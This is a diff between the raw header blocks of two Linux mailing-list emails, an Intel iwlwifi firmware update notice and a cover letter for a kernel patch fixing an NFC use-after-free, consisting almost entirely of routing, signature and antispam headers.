@@ -1,184 +1,103 @@
-Authentication-Results: smtp.subspace.kernel.org; arc=pass header.oldest-pass=0 smtp.remote-ip=198.175.65.15
-ARC-Seal: i=2; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=pass;
-	t=1797525262;
-	b=UzYYGq4yjuItmWO0eS/n053m+ujevTOg9IjF4cNbi4/zkqj4ThmGDlSzz1HzWwUG3hT2
-	 1YwP03q1ESLGXtVnP2e2F2EOMatA3iLP6EJTS2pe0GcIqPb9cRTLCgJf/7GxvQtWPGcpI
-	 zZ1mtg00AM1IcxzXomNj4MyqsWKEikHICMUDcyKR86TTcMConJSlT7mkwkdXiOrBgq4Jl
-	 /B9ypBvBTJ7J4+wc0mt2Xyv5dAZwHtkAW1rpHV+aYszhylu5HcTIz2Qq53Y9lMyIdtVUh
-	 4XASWJnN1jR4fy+wP1voCx3A89WOLnhXyBZATRaxq8FQW8kwJnzNSzSqchWiz3KXWCQ==
-ARC-Message-Signature: i=2; d=subspace.kernel.org; s=arc20261015;
-	a=rsa-sha256; c=relaxed/relaxed; t=1797525262;
-	h=DMARC-Filter:DKIM-Signature:X-CSE-ConnectionGUID:X-CSE-MsgGUID:
-	 X-IronPort-AV:X-IronPort-AV:Received:X-CSE-ConnectionGUID:
-	 X-CSE-MsgGUID:X-ExtLoop1:X-IronPort-AV:Received:Received:Received:
-	 Received:Received:Received:From:To:CC:Subject:Thread-Topic:
-	 Thread-Index:Date:Message-ID:Accept-Language:Content-Language:
-	 X-MS-Has-Attach:X-MS-TNEF-Correlator:x-ms-publictraffictype:
-	 x-ms-traffictypediagnostic:x-ms-office365-filtering-correlation-id:
-	 x-ld-processed:x-ms-exchange-senderadcheck:
-	 x-ms-exchange-antispam-relay:x-microsoft-antispam:
-	 x-microsoft-antispam-message-info:x-forefront-antispam-report:
-	 x-ms-exchange-antispam-messagedata-chunkcount:
-	 x-ms-exchange-antispam-messagedata-0:Content-Type:
-	 Content-Transfer-Encoding:MIME-Version:
-	 X-Exchange-RoutingPolicyChecked:X-MS-Exchange-CrossTenant-AuthAs:
-	 X-MS-Exchange-CrossTenant-AuthSource:
-	 X-MS-Exchange-CrossTenant-Network-Message-Id:
-	 X-MS-Exchange-CrossTenant-originalarrivaltime:
-	 X-MS-Exchange-CrossTenant-fromentityheader:
-	 X-MS-Exchange-CrossTenant-id:X-MS-Exchange-CrossTenant-mailboxtype:
-	 X-MS-Exchange-CrossTenant-userprincipalname:
-	 X-MS-Exchange-Transport-CrossTenantHeadersStamped:X-OriginatorOrg;
-	bh=rXqqF9p2oKcPW4aVB5iU06inn2mKMM6AiE/UJm6NMdI=;
-	b=j+ZceRDdBz40/f1ziEJo7hA32mCjfP9LxbA6U7PITmCYhERJD9FwlPA8+4neiqpZr+Hw
-	 TirlMqLG5DADP3lhGKaz3g63kTbzuE/ZcrqOvyCPTa34Hp0ybqBn2/QzG3TPtRmyXw/fp
-	 mH52hkMIXMvnAjRoW+O7h+sjls6NHpMJqqUmgzIyKOE1TotE2l/EiMO4OgXqFpOgjy4BU
-	 hVeB+q8nuhoxFHWZUexFbMY0dyVquXb2/qIa0B0p3dkL0QGbdyiSALXKR/Hdndn4xAKTd
-	 x2PBsDL6AWGAxt5xcAtxd2p4G17a3l/cLq80vvAaiuqjtpe1UJ23ic5vaTdnmxNE0EA==
-ARC-Authentication-Results: i=2; smtp.subspace.kernel.org; 
-	dmarc=pass header.from=intel.com;
-	spf=pass smtp.mailfrom=intel.com;
-	dkim=pass header.d=intel.com header.i=@intel.com header.a=rsa-sha256 header.s=Intel header.b=HpoBDByM;
-	arc=pass header.oldest-pass=0 smtp.remote-ip=198.175.65.15
-Received: from mgamail.intel.com (mgamail.intel.com [198.175.65.15])
-	(using TLSv1.2 with cipher ECDHE-ECDSA-AES256-GCM-SHA384 (256/256 bits))
+Authentication-Results: smtp.subspace.kernel.org; arc=none smtp.remote-ip=209.85.216.44
+ARC-Seal: i=1; d=subspace.kernel.org; s=arc20261015; a=rsa-sha256; cv=none;
+	t=1797527099;
+	b=UqwyJZPGyZtNVzw61MK0EOuHhNjTl2IcjRS+SWPksP8ftmYf/hW+rkv+VMKubJ7IQBSE
+	 bn/2wu/epsRY6idC5G2nG0xzbDPkK/VpPdUDVFGsl9CkVXm9gAjeeawnt1u2B/QsSgWN9
+	 0t+BbgI6xC89995IUY6CkBuJwBi1f2wlAXGVJLFWiqr5uxcSb1i68f5jBZQc7Wd+0AjiO
+	 sphsfpwjbrvfgqNFwA4E6p//Mkr5DhhUvjX/fOoZhw8TSpSU8jKbhdptOKU5e6Ma0ZqGA
+	 ko4uauXF7/kUuxA5IsGR9J2EHP2eZFTWkw6oIK43neZzWn5VQVTDWvCfv3MwqkPnHhg==
+ARC-Message-Signature: i=1; d=subspace.kernel.org; s=arc20261015;
+	a=rsa-sha256; c=relaxed/relaxed; t=1797527099;
+	h=DMARC-Filter:Received:DKIM-Signature:X-Google-DKIM-Signature:
+	 X-Forwarded-Encrypted:X-Gm-Message-State:X-Gm-Gg:X-Received:Received:
+	 From:To:Cc:Date:Message-ID:Subject:MIME-Version:Content-Type:
+	 Content-Transfer-Encoding;
+	bh=Twfc/f5ct+QX2HPu7fX9sVFjD0sxiFvEgF6DQsAsIsY=;
+	b=M7mfATGvqaw7KRdKp83YC5/JS1/W9Am2B+Hoih8MudxN7tutGZDDn0g3c1glqm4CUMPX
+	 9LBTCbWJCejOwcZvCI3RqOdfi/XKTdNiZQxIiRiHwL9UaBsHmRxJxCg6gQ9bqA0PzBV85
+	 41QA/4MJzQZiHpCaeXqZzoXKI7HPV0UXSNtLZD+PO+uS3C+2PbUm/FpExoREEij7HSSAa
+	 9Aw8KR82HB+Q2bKQnLABp+hBLjSVBY484FrjSzBPPDfSTpZO7CbTRasbSn+qnZ5qWHhGX
+	 zmM2wXSIE+KqrShPt0foKvULn+8GBsWvMpJB+Ca7WU3QA5pUlaeQ91a0AE+rxwIt3tQ==
+ARC-Authentication-Results: i=1; smtp.subspace.kernel.org; 
+	dmarc=pass header.from=gmail.com;
+	spf=pass smtp.mailfrom=gmail.com;
+	dkim=pass header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=z8Ffao+H;
+	arc=none smtp.remote-ip=209.85.216.44
+Received: from mail-pj1-f44.google.com (mail-pj1-f44.google.com [209.85.216.44])
+	(using TLSv1.3 with cipher TLS_AES_128_GCM_SHA256 (128/128 bits)
+	 key-exchange X25519 server-signature ECDSA (prime256v1) server-digest SHA256)
 	(No client certificate requested)
-	by smtp.subspace.kernel.org (Postfix) with ESMTPS id B6C89606A31D
-	for <linux-wireless@vger.kernel.org>; Thu, 17 Dec 2026 16:34:20 +0000 (UTC)
-DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org B6C89606A31D
-Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=intel.com
-Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=intel.com
+	by smtp.subspace.kernel.org (Postfix) with ESMTPS id 19410606A85C
+	for <linux-wireless@vger.kernel.org>; Thu, 17 Dec 2026 17:04:57 +0000 (UTC)
+DMARC-Filter: OpenDMARC Filter v1.4.2 smtp.subspace.kernel.org 19410606A85C
+Authentication-Results: smtp.subspace.kernel.org; dmarc=pass (p=none dis=none) header.from=gmail.com
+Authentication-Results: smtp.subspace.kernel.org; spf=pass smtp.mailfrom=gmail.com
 Authentication-Results: smtp.subspace.kernel.org;
-	dkim=pass (2048-bit key) header.d=intel.com header.i=@intel.com header.a=rsa-sha256 header.s=Intel header.b=HpoBDByM
+	dkim=pass (2048-bit key) header.d=gmail.com header.i=@gmail.com header.a=rsa-sha256 header.s=20260707 header.b=z8Ffao+H
+Received: by mail-pj1-f44.google.com with SMTP id 98e67ed59e1d1-3b83df6b9baso500933a91.3
+        for <linux-wireless@vger.kernel.org>; Thu, 17 Dec 2026 09:04:57 -0800 (PST)
 DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
-  d=intel.com; i=@intel.com; q=dns/txt; s=Intel;
-  t=1797525261; x=1829061261;
-  h=from:to:cc:subject:date:message-id:
-   content-transfer-encoding:mime-version;
-  bh=rXqqF9p2oKcPW4aVB5iU06inn2mKMM6AiE/UJm6NMdI=;
-  b=HpoBDByMv9VC8lnk21Nx3/7CoPfbDkELxRetqDcuZMGJw33uSFdHLNLc
-   Vy0s36miv23UIUTfj7zfKcHveISZMoCnEw3/1POpM2J4N2HennzWXiceO
-   yrHgLhjPBA9VyYl24y9T8+LMseyjNqlDQxcaNsXwRlh640fBortd4gSwa
-   qXqjrsV6DJr0L4OLZQILi62Ryp/zCKLVgAo54yQDXlvA9ZPrdlWdPxhND
-   omN39pPwXkA3ZiCtVFlOaOPRW3IcmQVMx9X8dNDnEC0hEZ8VWug0MEAK0
-   sbBZCA2e3DQaGT0M84EHXsqGmUHhTKaMvYQfWMT/uE3JuyUQUXtSfxt3W
-   g==;
-X-CSE-ConnectionGUID: QIgkag7sT3GgcMqowtmM3g==
-X-CSE-MsgGUID: b7wSTaP9QtC/yQ+17tob6w==
-X-IronPort-AV: E=McAfee;i="6800,10657,11999"; a="6667767"
-X-IronPort-AV: E=Sophos;i="6.29,107,1794902400"; 
-   d="scan'208";a="6667767"
-Received: from fmviesa011.fm.intel.com ([10.60.135.151])
-  by orvoesa107.jf.intel.com with ESMTP/TLS/ECDHE-RSA-AES256-GCM-SHA384; 17 Dec 2026 08:34:20 -0800
-X-CSE-ConnectionGUID: d9zq4AYITAyVIogVNQBgjA==
-X-CSE-MsgGUID: 06dKISiLScSyd9Zd9PXpxw==
-X-ExtLoop1: 1
-X-IronPort-AV: E=Sophos;i="6.29,107,1794902400"; 
-   d="scan'208";a="19450324"
-Received: from orsmsx901.amr.corp.intel.com ([10.22.229.23])
-  by fmviesa011.fm.intel.com with ESMTP/TLS/ECDHE-RSA-AES256-GCM-SHA384; 17 Dec 2026 08:34:19 -0800
-Received: from ORSMSX901.amr.corp.intel.com (10.22.229.23) by
- ORSMSX901.amr.corp.intel.com (10.22.229.23) with Microsoft SMTP Server
- (version=TLS1_2, cipher=TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384) id
- 15.2.2562.58; Thu, 17 Dec 2026 08:34:19 -0800
-Received: from ORSEDG901.ED.cps.intel.com (10.7.248.11) by
- ORSMSX901.amr.corp.intel.com (10.22.229.23) with Microsoft SMTP Server
- (version=TLS1_2, cipher=TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384) id
- 15.2.2562.58 via Frontend Transport; Thu, 17 Dec 2026 08:34:19 -0800
-Received: from SN4PR2101CU001.outbound.protection.outlook.com (40.93.195.53)
- by edgegateway.intel.com (134.134.137.111) with Microsoft SMTP Server
- (version=TLS1_2, cipher=TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384) id
- 15.2.2562.58; Thu, 17 Dec 2026 08:34:18 -0800
-ARC-Seal: i=1; a=rsa-sha256; s=arcselector10001; d=microsoft.com; cv=none;
- b=ojd414XtmB7nlS+or4WFKLBu7FTWN5PFfWcReK9LPjKCFwlf1zQgN1hYh0OycNLcLjH+9AdOFz+IFQpXwZ6dUvWo5q75TQaEwZifzJpkxpRdAYCNnAT8CKzui6ZlTdzMsFIQeysJ7kG2A6JsH0OhsAHzmrX7F8KzkfrGVXYY4DLL8h+AbYBQQiMcSIhgvy8CizhCnM4rTYOr2LRgIHKdZrb3COsnZRiOH9tDWC+psQPi30XrJcUuDTrovFi+hS4OtdJrHXwJA23oT3Py1ueJy24iY/1ywTPJmEGZ8JwBT/zUWXKiPEOg9usRAAfucNtML5cqiKbFKJF8053r3xgmSA==
-ARC-Message-Signature: i=1; a=rsa-sha256; c=relaxed/relaxed; d=microsoft.com;
- s=arcselector10001;
- h=From:Date:Subject:Message-ID:Content-Type:MIME-Version:X-MS-Exchange-AntiSpam-MessageData-ChunkCount:X-MS-Exchange-AntiSpam-MessageData-0:X-MS-Exchange-AntiSpam-MessageData-1;
- bh=rXqqF9p2oKcPW4aVB5iU06inn2mKMM6AiE/UJm6NMdI=;
- b=Us/5lD3C5lOC1bwg5gawX7+o2bD4JJmam4r5pcTzf32elbMCzh/fy/UdxL6QvxeqIg6tgpSBcPsR9wwexzAFBUmyftalLSn+GuIGSzFCwC1tAp39G2nw8vuuE+FUev5pJPs0oJzV7N59LSDJutGgSJhrFolQe7QeDw2jPHRqpsrGVMilTp8itmXYn89QGApT5foPQ9kD0PqrgSzt7s6lj/y8eZoRwHmvfrZkuvS+ZGPygf5OnXkm8pVRzdhJpes70x4AK51ixvP5CPcngcDa9yQ3Bnir30ctHvGQwvVxRFMw+Yqn4Ll/NmWNlyN74Uij57TOxzxayGV8uKMRGd6Uwg==
-ARC-Authentication-Results: i=1; mx.microsoft.com 1; spf=pass
- smtp.mailfrom=intel.com; dmarc=pass action=none header.from=intel.com;
- dkim=pass header.d=intel.com; arc=none
-Received: from DS4PR11MB675443.namprd11.prod.outlook.com (2603:10b6:8:507::5)
- by DS6PR11MB571989.namprd11.prod.outlook.com (2603:10b6:8:49a::7) with
- Microsoft SMTP Server (version=TLS1_2,
- cipher=TLS_ECDHE_RSA_WITH_AES_256_GCM_SHA384) id 15.21.709.15; Thu, 17 Dec
- 2026 16:34:15 +0000
-Received: from DS4PR11MB675443.namprd11.prod.outlook.com
- ([fe80::11f1:472e:6c1d:5a22]) by DS4PR11MB675443.namprd11.prod.outlook.com
- ([fe80::11f1:472e:6c1d:5a22%3]) with mapi id 15.21.0731.009; Thu, 17 Dec 2026
- 16:34:14 +0000
-From: "Korenblit, Miriam Rachel" <miriam.rachel.korenblit@intel.com>
-To: Josh Boyer <jwboyer@kernel.org>, "linux-firmware@kernel.org"
-	<linux-firmware@kernel.org>
-CC: "linux-firmware@kernel.org" <linux-firmware@kernel.org>, "Grumbach,
- Emmanuel" <emmanuel.grumbach@intel.com>, "Dreyfuss, Haim"
-	<haim.dreyfuss@intel.com>, "Damary, Guy" <guy.damary@intel.com>,
-	"kyle@infradead.org" <kyle@infradead.org>, "Hutchings, Ben"
-	<ben@decadent.org.uk>, Linux Wireless <linux-wireless@vger.kernel.org>
-Subject: iwlwifi firmware update 2026-12-17
-Thread-Topic: iwlwifi firmware update 2026-12-17
-Thread-Index: Ad2ORHHaqwI2wU/GTwKpGEWRLq0vug==
-Date: Thu, 17 Dec 2026 16:34:14 +0000
-Message-ID: <DS4PR11MB675443590D4CC845A7A04C3851A35D2@DS4PR11MB675443.namprd11.prod.outlook.com>
-Accept-Language: en-US
-Content-Language: en-US
-X-MS-Has-Attach:
-X-MS-TNEF-Correlator:
-authentication-results: mx.microsoft.com 1; dkim=none (message not signed)
- header.d=none;dmarc=none action=none header.from=intel.com;
-x-ms-publictraffictype: Email
-x-ms-traffictypediagnostic: DS4PR11MB675443:EE_|DS6PR11MB571989:EE_
-x-ms-office365-filtering-correlation-id: 5821be27-2c67-49c2-a9b5-08df5c5b965b
-x-ld-processed: 46c98d88-e344-4ed4-8496-4ed7712e255d,ExtAddr
-x-ms-exchange-senderadcheck: 1
-x-ms-exchange-antispam-relay: 0
-x-microsoft-antispam: BCL:0;ARA:13230040|23010399003|366016|1800799024|376014|11063799006|56012099006|38070700021|18002099003|261021121427099003|261022105027099003|261022075727099003|261021123027099003|261009223027099003|261022115727099003|261026140227099003|261028144727099003|261102123227099003|10067099003;
-x-microsoft-antispam-message-info: ALdJ3dlGHvaQajUm56Sv8intyNGuH6sZjaIMu+phnjGKPV5pg+geadfXMEnfWvN3gCfFPv12LAiW7DdQY3bxpL6VyB1iEMF5l+qpbJZzjxL06blyupSNHpzSX1piP9kqbDbTnH265tJ0eN8F8njaCZJiCExiA2krQpfMSHQiDwQZAoXEl5LS58Rkt3QI+CycWOyr8hCc5ZR3XV2FFP7/R2Ki01LI4GgfdW7GxOhnQlMHuuyWCNbsIt3xsUOgHDASmBfupy71PpNuZjVkHmHIvqFNmH+nt3ANlkXdKKXRmuTnt+MmyEfCTCdUByz9ZGdT3tBVc5/fvxkbVAoSq0ehG/dct2yMm1l9T9g/HnQlNVfTOzBWczOOSYPaA3V/Zvc5r0fAUuQeeRy7ZVqJ7g8muXTyA3iVfcyFUe4Auy4D10iy0kSdk03j6Erg0eXpSyOz8ISqznHiRKk1/kz2C7Z4eAnuRF7MMGo1jYqs1HuCFoi0t68OezI2BZvKg5knede//DlA3T5ix7X6+p2TKLvr2OH6BDTdcTpCj6GKc62b1eJ79UQVWSa5x3WitiPqRMwK4RFhfkhTUfKC2+oOcCIGWCiEcMREReXGmA4+rM7WyIgOBU+vZtv4EHvTKv0CAJSuMsLD7Vb283mbSEZUahtJpZmFhu9rbnG2P2cqdOUuXrvlGVMOQk1NbY8ROgHAFInj
-x-forefront-antispam-report: CIP:255.255.255.255;CTRY:;LANG:en;SCL:1;SRV:;IPV:NLI;SFV:NSPM;H:DS4PR11MB675443.namprd11.prod.outlook.com;PTR:;CAT:NONE;SFS:(13230040)(23010399003)(366016)(1800799024)(376014)(11063799006)(56012099006)(38070700021)(18002099003)(261021121427099003)(261022105027099003)(261022075727099003)(261021123027099003)(261009223027099003)(261022115727099003)(261026140227099003)(261028144727099003)(261102123227099003)(10067099003);DIR:OUT;SFP:1101;
-x-ms-exchange-antispam-messagedata-chunkcount: 1
-x-ms-exchange-antispam-messagedata-0: =?utf-8?B?cHpPbzcrVG9scVUwR0FDbVhEVkQ5WkNLMWxYSmRnM0tldTkwbGgyanJBeHZV?=
- =?utf-8?B?SmN3cUh2L0RQdC9GWk8vY0MwdGxKTjRkUUpkR0tqRmlzOWlFUkRFd2lOdHBv?=
- =?utf-8?B?UjFoUjd6NE1aS3RwQVJvY2U5ZEdmOWgzT1NiU2dMNnUwclE1aDU0K3cyL0kx?=
- =?utf-8?B?Wkp1YnF5WjJuRDlmVjFnTk05ai8xTkVaL3U4V2xMbVRIRjlPK2ttRVBaaGxC?=
- =?utf-8?B?dzBhMU4wSHl1aHlTMjArOXNrZEJFeC9rMHM3UUJSU2szVHFBSnhHQ1Z0Szhn?=
- =?utf-8?B?VkJ2cXh3dVl3YTc0ZDVGZyt0OXJieG4wSzhSbnB4d1lqL1k1eXBYWFIvWGJj?=
- =?utf-8?B?TGVJZFZXRytuK0V0TE4rSzhtbTQ4STcvYm1aR20xWWRsUnpSOGwvdlRWdldR?=
- =?utf-8?B?a1F2bitLemhvZ1d4cG9GeG1kZTRYbG45T0d1eHM1aDZyNHBnSU40MS80R2xI?=
- =?utf-8?B?c05FcUUyMlRYRGpIN0hHdk9XMFZ3Y0UrMU5kZ3pPbUZLK0ZMK1hoSFh3M2xO?=
- =?utf-8?B?WkJzUSthK0V0dGxzbHFFNk9kZ1RMcGdmQUxITDJrakJYMjA3NC9xenYyR1ZQ?=
- =?utf-8?B?amp6MzEvRk9FcmxuNDZVRi8xQXVITFV0eGptblZRV1BGWmliMEd3UUt2aWI4?=
- =?utf-8?B?VHV6MTh4RE53aGQ2RklWdE1Ca2xiaHNFZW9HeDBJU2dnZzNuTUNBOFdlZUxS?=
- =?utf-8?B?TitpZ2xSdTF4dHNQdHZwSWIyYlVkdjIyd2hKVGhSanUrVVM0MTZNb3ZDV1dX?=
- =?utf-8?B?RG5OZVVldnkrU1ZjdlZkRi9lMGQ0UGRhZngycXBhYVBwTy9wOWJuR21xNWk0?=
- =?utf-8?B?enBzeFJ4QlB1TzBMc1c2dHlkaGxCWHVlY0NNN29QZnpyZ0ZhL1cwMit6aTcx?=
- =?utf-8?B?bGhEVm9LNlh5UEZ2RE04WmZ1UW1oR0Z5a2w5WldJVkJvc0VzanRDNjdSNW1S?=
- =?utf-8?B?TGRDN0c1L2t5L01VYUhJbUhNdHJwNDcwWXlwUU5adGVUUms5NWlkbUtMdlNl?=
- =?utf-8?B?TUhJbHdNMEhFbWNHNUZZOVhPcU1zUVprQzhUZW1YQUo1UkIxc3BMTVJaVzV4?=
- =?utf-8?B?UU14bjN1OENKb2pHMmNmeVZteWY5QjZldWtrWU9aeXcxOGFkV3RITmlNTkJI?=
- =?utf-8?B?bnRoV01lOFM5Rjl0WjNseWVSTVRxSjRZRTBlK0pSdXNMNE1XSTRWZ0JITlls?=
- =?utf-8?B?Y2taQ2ZZZUlvcy8wY0VQU3lQOXpqV0xrUkZ3MlhLRUh3MHpTL2dLYkRob2J5?=
- =?utf-8?B?WFYzM2tmditRSkRabjJ6WXR4cnlINGtPTGxycWtyYTJVV3QrZkJaZXc0QkxL?=
- =?utf-8?B?aVNyVmxLajRYOFV1NU5kWmFwNmsxaStSd00yZWI0czNMd09OUnU2ZWUzNlJu?=
- =?utf-8?B?QVBVYmdjVVdoQ1hWUE90ZFBvWG9HR055T0lRM3VMRlJaR3M3SHJHNWc5U3Vx?=
- =?utf-8?B?Ui90RjgxUkMxRFR0QTlxUytXcG1qMUtmYzV6K0E2QmtMQkpueVdzOGdGRFVh?=
- =?utf-8?B?ZHJYVVV0VXY3WmVsdFVLd1J2UjdRd0NpR2Q3MjBwRytzWUxTcjUrbDNtbldV?=
- =?utf-8?B?R1Jpend4U2Y4VndBbk9WbGl1RHNLS01vSlNaWHBXK2pJbVFxZ2s5UXFJa2Fo?=
- =?utf-8?B?VE9obHJNU2lxdkZZUkk0RUNPdHlDWThqeERTbDVJc1k3dmtJQ2FtUXFyb3Bh?=
- =?utf-8?B?R3NkbDVRSC9mdG5EYkF5cVdEdjJsbXRTSTgxUHlvKzE5eE9Hbi9xTHQwZzNp?=
- =?utf-8?B?YjlUY0lFeE4vcDRiN1pvTFFZMUdYR0ZQRE9udWJibDlPdHNCVUhwblJOSjRu?=
- =?utf-8?B?ZTN4c3dxS3FabFkzMmo0NmZ2MUR6dHBNV2hPa2U1V1lSSWRHc1VMMVlFNDh5?=
- =?utf-8?B?ZWRuZU9lR2JHWDJSdGs2WWc2K3ZIZUs2c2I4MExITXBBMTVUYUpvTG4yQVV5?=
- =?utf-8?B?SFM3N082blBialpKUnY4bFRtUi9CZ3RRd2RKYjBHYU0zbWhkV29Qd2JsV05o?=
- =?utf-8?B?T3RRWTZyS2g4L3JFMEJIVS9idmR1STRCYXZGdURSN1o3eFJQNk5lakhpU2dh?=
- =?utf-8?B?TXJxSENKQjN3VWdad3p5TlhCNzRPa1lPSTJvYTZDR2RaNGxhdUN5Tk4vNE1l?=
- =?utf-8?B?YzVidnZIMjliSUVRZk5Od2VvbE9RRkFjTjhaNWtMTGloWnpqNVMvbFZRZTJH?=
- =?utf-8?B?NlkwcjJVbEVGRnN5Y0JPa2ZRWEo0dmFjczRvc2dqNVNVNHc4RnB3L0llL016?=
- =?utf-8?B?RVJUTlQrdktYZUNXRHVKaHlmZnd3YmEvZDdXTC9ncUFGVkFncTg1TUFrRktG?=
- =?utf-8?B?d1FzOUtEMkJxRFRSM0ZPbVA4YjRFREdxazRuWE93L3R4NWdsQWx0TFp2NXpW?=
- =?utf-8?Q?FavBh8BQkNIM8EYA=3D?=
-Content-Type: text/plain; charset="utf-8"
-Content-Transfer-Encoding: base64
+        d=gmail.com; s=20260707; t=1797527097; x=1798131897; darn=vger.kernel.org;
+        h=content-transfer-encoding:content-type:mime-version:subject
+         :message-id:date:cc:to:from:from:to:cc:subject:date:message-id
+         :reply-to:content-type;
+        bh=Twfc/f5ct+QX2HPu7fX9sVFjD0sxiFvEgF6DQsAsIsY=;
+        b=z8Ffao+H2xuo6ZKM++i8il6HUlUQlpBe7KBvUBZJTKC50/AqCfSAqVicoYT8jsjfz8
+         53/c0Kg5a6vvt2vDDEL3cIn16Ac+SRxX1Fe/KK6oEqeCz8WgjqYLOtJ8BA/0C0SA0R2b
+         7jJFMfJa5MMuypa3I6dGaC2tC33UmjUm27jlSuzedAJKLNTjF/nuULfm7Ud3i62YTAIh
+         GJ2JbDYxD6siz9vjOdAn6/S/RKSjSn+A/OfMV+tmHLM7jpIiTFNLCAfRKLzzEXBaRBGh
+         w0rWPrsPRc6KeWBsH3GuJhJE+Izyj5oc9KarOh+n6hV5OcJOCpiDT9btmNOAnMd9K+3/
+         et0g==
+X-Google-DKIM-Signature: v=1; a=rsa-sha256; c=relaxed/relaxed;
+        d=1e100.net; s=20260707; t=1797527097; x=1798131897;
+        h=content-transfer-encoding:content-type:mime-version:subject
+         :message-id:date:cc:to:from:x-gm-gg:x-gm-message-state:from:to:cc
+         :subject:date:message-id:reply-to:content-type;
+        bh=Twfc/f5ct+QX2HPu7fX9sVFjD0sxiFvEgF6DQsAsIsY=;
+        b=Zw/ySzwIIG3F0bgA43oqzr2rJZ1KZY4PhssyJYEvCFlXN8GrF7S2Gi8R5mBM/BHb6H
+         YpaPoG/DLR6LIZVo+B2l+amtKXGr56ej7qAK9jtHoIQgLlCZ2aH+8UfFUjWer/cvQZL7
+         Qu8DX9N7ULMnvHAQaRKV9Sx/MGFvBg8Whv1eJ+SdJUzF5uXO0Zqno8i/+afJnuYyx228
+         3zfD4Ho8aXB07dKxL6WXditWdBPOXDgGq6y4tE03JXcgL+22mDS1cSysdySpW4CCxGs8
+         uR8iRfrKYAg1fLF5hm3GDX6Cn0er/Md1cclNgnjRfa3oX4KqyiUAvuEft+jwRGoplYM5
+         UsoA==
+X-Forwarded-Encrypted: i=1; AL+hErH3s2HAcUcSX7R5u3ERMqAsaZs75a30mz95WVse/YmF7+w0oFIq+BO/ENnVEwr9GbJYjTg+qZbAYLoNZI6hvg==@vger.kernel.org
+X-Gm-Message-State: AB4q+uFG1M2eG1w8Y5o3IeO8tvolyK1jl1VzBmC2XVJvz3jAeWtHpmBx
+	sTJ/2/5Wjeh2g6GDErhMQYtOuE2r3u8PVrXLo8gWdh6kRMU5/KGVPLAp
+X-Gm-Gg: AZFdTZcoTnPIRL8eg9AEeIwqCF9PxIaaaOzrAyaqYZKc5lBJV+U3NGgh+2a9vn5Y/0j
+	gginAig4xDvlyY6naxiKiqaPUPqBLjs1h9nRxDzS+/n3p294FLdqj0T1ONBt136Zy6AyVu+G8i1
+	GKCB/tJGE+aJi5c+Tnq4Rarvdo5O+i5n0V7WPtyrd5dI9ymIotwSmW76QFReO5feF15NrN1GBUX
+	cqWm4GTE9D9osBbhNfe8mLI0XmZC6dyh4WBjNzejjMax16PA+NzyUi5oDisNl5fUz0ob3pJ8TOn
+	ZPN7Tk4PrvFDSXdeZ6YpwHi1W/YdQKx/HBTK60toqLBRkcbC2FVD0dlxTOB9BxZN8MSkGc0TxHg
+	g00DEFXUOxvWyR6qvclQXM8Y5YqLh8VXWkO+owsN5wZI/2cQhhhS36pJV4dUdc0bFMe/tiwt+jP
+	IVkLaoYzmXd4Bbp4RcW0SZxXYXKA7IYmNWf87i5cFd9Pm5DhSFrsK5tqd06aGyJ60N11rf6iyMY
+	7uzz5xFVa3dRLV2q4rVpbzUG3DgC0qVLGJnGg/VdDhiRSu0R9Fhi4K69Csx6N4UodOPgP38e2ei
+	YFqaTu9TYQ84yRHuhyGu4MzmG6AqZJIVfFTDtjOgXWEhgMhnr1yRBF6/Rs5I9e7GRXkATqL4PMt
+	DAEmafzBe4NcCZ6WCsbIS5j2GUe3Gvuw=
+X-Received: by 2002:a17:90b:2552:b0:3b3:b858:cc92 with SMTP id 98e67ed59e1d1-3b9701fa4bemr2040511a91.63.1797527096778;
+        Thu, 17 Dec 2026 09:04:56 -0800 (PST)
+Received: from cover.eml (n058152022226.netvigator.com. [58.152.22.226])
+        by smtp.gmail.com with ESMTPSA id d2e1a72fcca58-8ef797055f3sm8784666b3a.16.2026.12.17.09.04.51
+        (version=TLS1_3 cipher=TLS_AES_256_GCM_SHA384 bits=256/256);
+        Thu, 17 Dec 2026 09:04:56 -0800 (PST)
+From: Yuqi Xu <xuyuqiabc@gmail.com>
+To: netdev@vger.kernel.org,
+    oe-linux-nfc@lists.linux.dev
+Cc: David Heidelberg <david@ixit.cz>,
+    Mark Greer <mgreer@animalcreek.com>,
+    "David S. Miller" <davem@davemloft.net>,
+    Eric Dumazet <edumazet@kernel.org>,
+    Jakub Kicinski <kuba@kernel.org>,
+    Paolo Abeni <pabeni@redhat.com>,
+    Willem de Bruijn <willemb@google.com>,
+    Simon Horman <horms@kernel.org>,
+    linux-wireless@vger.kernel.org,
+    stable@vger.kernel.org,
+    Vega <vega@nebusec.ai>,
+    Ren Wei <weir@nebusec.ai>,
+    xuyq21@lenovo.com
+Date: Thu, 17 Dec 2026 23:49:42 +0800
+Message-ID: <cover.1797522582.git.xuyuqiabc@gmail.com>
+Subject: [PATCH net v7 0/1] nfc: digital: fix use-after-free in unregister
 X-Mailing-List: linux-wireless@vger.kernel.org
 List-Id: <linux-wireless.vger.kernel.org>
 List-Post: <mailto:linux-wireless@vger.kernel.org>
@@ -188,72 +107,1235 @@ List-Unsubscribe: <mailto:linux-wireless+unsubscribe@vger.kernel.org>
 List-Owner: <mailto:linux-wireless+owner@vger.kernel.org>
 Precedence: list
 MIME-Version: 1.0
-X-Exchange-RoutingPolicyChecked: jFb4m8Hfx5bzzDf7b0d+l2qyBMObF4o5supLkFAhX5MQ1bJ8S2sx0WwJkItL3DQqp9zrp0j0/N4J6DPEncIS6Ds9ZXRqrIMnEkbAEJjV1W9TD58CydI7dclGm3b3jxfUgSlobzosILM1mg4MF0pnFlmpxvylfLxcT7dsO6ZQj1Lvxv5VR66qtkxahQrFU+6ZlPHYWQyIo8OHNbnzY+a0DTmyuT7+/xTEt0CiLTHF4Ca3d7QucOMTKnQ5+A2o3gUKVnuuSTg1iOaOGkvAQnsYdQify0VjopSicUlpn+cLuHH8ytND1s99IEMje6DHIJ9eyi0NxQQztXAsro4Y6KKGhQ==
-X-MS-Exchange-CrossTenant-AuthAs: Internal
